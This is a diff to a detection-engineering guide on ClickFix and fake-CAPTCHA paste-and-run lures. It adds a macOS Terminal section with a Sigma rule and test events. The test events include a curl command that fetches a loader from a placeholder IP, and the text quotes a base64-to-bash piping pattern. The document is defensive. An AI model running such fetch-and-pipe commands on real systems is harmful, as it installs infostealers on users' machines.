@@ -1,8 +1,8 @@
 ---
 icon: target
 title: ClickFix and fake CAPTCHAs
-description: Catch the paste-and-run lure that gets a user to start PowerShell or mshta from the Run dialog, File Explorer or a browser upload dialog.
-badges: ["T1204.004", "RunMRU", "filters"]
+description: Catch the paste-and-run lure that gets a user to start PowerShell or mshta from the Run dialog, File Explorer or a browser upload dialog, or paste a command into Terminal on a Mac.
+badges: ["T1204.004", "RunMRU", "macOS", "filters"]
 attack: ["T1204.004", "T1059.001", "T1218.005"]
 ---
 
@@ -10,6 +10,7 @@ attack: ["T1204.004", "T1059.001", "T1218.005"]
 > 1. Alert when `explorer.exe` writes a value under `RunMRU` that names a script host and carries a URL, an `iex`/`iwr` call or a `#` comment, and keep your IT team's own Run commands in a [filter file](/docs/filtering).
 > 2. Add a process rule for PowerShell, mshta, cmd or curl started by `explorer.exe` or a browser with a URL or `#` in the command line. It's the only rule that sees the File Explorer and upload-dialog variants.
 > 3. Remove the Run dialog by Group Policy for staff who don't need it. Microsoft also suggests App Control rules that stop native binaries started from Run, which you can widen to script hosts for standard users.
+> 4. On Macs, alert on `curl` or `osascript` started by a shell with no arguments, and update to macOS 26.4 for its paste warning.
 
 ## Paste-and-run lures
 
@@ -25,6 +26,8 @@ Microsoft calls Lumma Stealer the most prolific ClickFix payload it has seen, de
 > [!FIELD] Microsoft Threat Intelligence, 2025
 > In an April 2025 Lumma campaign, the fake robot check copied an `mshta` command that fetched code from the attacker's domain, and the page told users to paste it into the Run prompt. Microsoft's hunting query for it looks for `explorer.exe` writing to the `RunMRU` key, and Defender raises "Suspicious command in RunMRU registry".
 
+## Windows Run dialog and File Explorer
+
 The Run dialog leaves two traces you can alert on, and the full key is `HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU`.
 
 | Evidence | Log source | Detail |
@@ -37,7 +40,7 @@ Microsoft notes that Windows only writes the `RunMRU` value when the command sta
 <Screenshot src="/images/docs/clickfix/runmru-regedit.png" alt="Registry Editor open at HKEY_CURRENT_USER RunMRU, with value a holding the PowerShell download command and lure comment, values b and c holding notepad and cmd, and MRUList set to acb" caption="Value a holds the full pasted command, and MRUList lists it first because it ran last. Ordinary entries such as notepad and cmd carry the same \1 suffix, which is why a bare powershell match fires on your admins." />
 
 
-## Common rule failures
+### Common rule failures
 
 The first rule most teams write keys on the word `powershell` in `RunMRU`, so try the events below against it.
 
@@ -65,7 +68,7 @@ level: high
 
 It misses the mshta and WebDAV lures and fires on every admin who types `powershell`. Before reading on, try to catch all three lures without the admin event. Keep the key match working in Defender too, where `RegistryKey` holds the key path and the value name is a separate column.
 
-## How to fix it
+### How to fix it
 
 > [!SUCCESS]- Show the answer
 > The fixed rule asks for three things at once: Explorer wrote the value, the value names a script host or downloader, and it carries something remote or hidden. A bare `powershell` or `cmd` has no URL, `iex` or `#`, so it stays quiet. The key match stops at `RunMRU` with no trailing backslash, which is what lets the Kusto conversion match `RegistryKey`. The [run keys](/docs/deeper/run-keys) page covers the same split for persistence.
@@ -127,7 +130,7 @@ filter:
 
 With the service desk exclusion in the filter, the rule stays the same in every tenant and your own install host is the only thing you maintain. Anchor it with `startswith` on the full command line. A `contains` on the hostname would let a lure that mentions `software.contoso.com` after its `#` walk past.
 
-## File Explorer and upload dialogs
+### File Explorer and upload dialogs
 
 The FileFix variant, which mr.d0x published in June 2025, moves the paste to File Explorer's address bar. The page opens a browser file upload dialog or tells you to press Ctrl+L in Explorer. The clipboard holds a command, a run of spaces, then a `#` and a decoy file path, so the bar shows a path to a document. Nothing reaches `RunMRU`, so the registry rule above can't see it.
 
@@ -171,6 +174,59 @@ level: high
 
 Expect some noise from browser-launched `cmd.exe` on developer machines and from shortcuts that pass a URL to PowerShell. Put those in a filter file by full command line, the same way as the service desk exclusion. The [lineage](/docs/deeper/lineage) page covers the wider parent-child approach.
 
+## macOS Terminal pastes
+
+The Mac version of the lure tells your user to open Terminal and paste a "fix" or an install command for a system utility. Microsoft has [tracked these campaigns](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/) since February 2026, delivering the MacSync, SHub and AMOS stealers. Gatekeeper checks apps opened from Finder and skips a script started from Terminal, so until macOS 26.4 added its "Possible malware, Paste blocked" prompt nothing on the Mac questioned the paste. Patch older Macs first.
+
+Macs have no `RunMRU`, and your logs won't hold the pasted line in one piece. A paste such as `echo '<base64>' | base64 -D | bash` starts one process per command, with the `echo` built into the shell, so you get `base64 -D`, a bare `bash`, and then whatever that `bash` starts as it reads the decoded script line by line from the pipe. Match the bare `bash`. A shell that reads its script from a pipe has no arguments, while the Terminal window's own login shell shows as `-zsh` and a script on disk shows its path.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-20"
+title: Download or AppleScript started by a piped shell script
+id: 8f4a6d21-0c7e-4b93-a5d8-3e1b9f7c2064
+logsource:
+  product: macos
+  category: process_creation
+detection:
+  selection_parent:
+    ParentCommandLine:
+      - 'bash'
+      - 'sh'
+      - 'zsh'
+      - '/bin/bash'
+      - '/bin/sh'
+      - '/bin/zsh'
+  selection_img:
+    Image|endswith:
+      - '/curl'
+      - '/nscurl'
+      - '/osascript'
+  condition: all of selection_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "The decoded paste fetches a loader", "Image": "/usr/bin/curl", "ParentImage": "/bin/bash", "ParentCommandLine": "bash", "CommandLine": "curl -fsSL http://198.51.100.24/loader.sh", "User": "jdoe"},
+  {"_expect": true, "_note": "The loader pipes the stealer into osascript", "Image": "/usr/bin/osascript", "ParentImage": "/bin/zsh", "ParentCommandLine": "zsh", "CommandLine": "osascript", "User": "jdoe"},
+  {"_expect": false, "_note": "A developer types a curl command into Terminal", "Image": "/usr/bin/curl", "ParentImage": "/bin/zsh", "ParentCommandLine": "-zsh", "CommandLine": "curl https://api.example.com/health", "User": "jdoe"},
+  {"_expect": false, "_note": "Homebrew downloads a package from its own script", "Image": "/usr/bin/curl", "ParentImage": "/bin/bash", "ParentCommandLine": "/bin/bash /opt/homebrew/Library/Homebrew/brew.sh update", "CommandLine": "curl --fail --silent https://formulae.brew.sh/api/formula.jws.json", "User": "jdoe"},
+  {"_expect": false, "_note": "The Contoso onboarding script fetches its package", "Image": "/usr/bin/curl", "ParentImage": "/bin/bash", "ParentCommandLine": "bash", "CommandLine": "curl -fsSL https://software.contoso.com/onboarding/bootstrap.pkg -o /tmp/bootstrap.pkg", "User": "jdoe"}
+]
+```
+```yaml filter focus="8-9"
+title: Contoso onboarding script
+logsource:
+  product: macos
+  category: process_creation
+filter:
+  rules:
+    - 8f4a6d21-0c7e-4b93-a5d8-3e1b9f7c2064 # Download or AppleScript started by a piped shell script
+  selection:
+    CommandLine: 'curl -fsSL https://software.contoso.com/onboarding/bootstrap.pkg -o /tmp/bootstrap.pkg'
+  condition: not selection
+```
+
+Developer tools that install with `curl ... | sh`, rustup among them, match as well. Filter each one by its exact command line on developer Macs, and leave the rule unfiltered elsewhere. If the attacker writes the loader to a file and runs it from there, the parent shows a path and you need a [LOLBin download](/docs/deeper/lolbin-downloads) rule instead. Malwarebytes has also seen a variant that opens Script Editor through an `applescript://` link and avoids Terminal, which SigmaHQ's Script Editor rule in the table below covers.
+
 ## Hunting tips
 
 - Read the `RunMRU` values on any host where you've seen a stealer, ahead of the process tree. The lure comment is often the fastest way to tie a host to a campaign, and Microsoft suggests flagging fake CAPTCHA and verification strings there.
@@ -192,11 +248,16 @@ Expect some noise from browser-launched `cmd.exe` on developer machines and from
 | [FileFix - Command Evidence in TypedPaths](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_filefix_typedpath_commands.yml) | SigmaHQ/sigma | The Explorer address bar history value `url1` with a URL, a `#` and a LOLBin (experimental) |
 | [RunMRU Registry Key Deletion - Registry](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_delete/registry_delete_runmru.yml) | SigmaHQ/sigma | Deletes of the `RunMRU` key or its values after the paste (experimental) |
 | [Mshta Spawned by Suspicious Parent Process](https://github.com/dcrowder252/threat-hunting-detections/blob/main/windows/lolbins-certutil-mshta-regsvr32/mshta_suspicious_parent.yml) | dcrowder252/threat-hunting-detections | `mshta.exe` under Explorer, Office or a script host, broader and noisier (experimental) |
+| [Suspicious Execution via macOS Script Editor](https://github.com/SigmaHQ/sigma/blob/master/rules/macos/process_creation/proc_creation_macos_susp_execution_macos_script_editor.yml) | SigmaHQ/sigma | Shells, `curl` and `osascript` started by Script Editor |
+| [Suspicious Browser Child Process - MacOS](https://github.com/SigmaHQ/sigma/blob/master/rules/macos/process_creation/proc_creation_macos_susp_browser_child_process.yml) | SigmaHQ/sigma | Shells and downloaders started by a browser on a Mac |
 
 ## References
 
 - [Microsoft: Think before you Click(Fix), analyzing the ClickFix social engineering technique](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/)
 - [Microsoft: Lumma Stealer, breaking down the delivery techniques and capabilities of a prolific infostealer](https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/)
+- [Microsoft: ClickFix campaign uses fake macOS utilities lures to deliver infostealers](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/)
+- [Malwarebytes: ClickFix finds a new way to infect Macs](https://www.malwarebytes.com/blog/news/2026/04/clickfix-finds-new-way-to-infect-macs)
+- [Elastic: Potential TerminalFix attack via remote Base64 encoded payload](https://github.com/elastic/protections-artifacts/blob/main/behavior/rules/macos/initial_access_potential_terminalfix_attack_via_remote_base64_encoded_payload.toml)
 - [Proofpoint: Security brief on the ClickFix social engineering technique](https://www.proofpoint.com/us/blog/threat-insight/security-brief-clickfix-social-engineering-technique-floods-threat-landscape)
 - [Proofpoint: Around the world in 90 days, state-sponsored actors try ClickFix](https://www.proofpoint.com/jp/blog/threat-insight/around-world-90-days-state-sponsored-actors-try-clickfix)
 - [mr.d0x: FileFix, a ClickFix alternative](https://mrd0x.com/filefix-clickfix-alternative/)
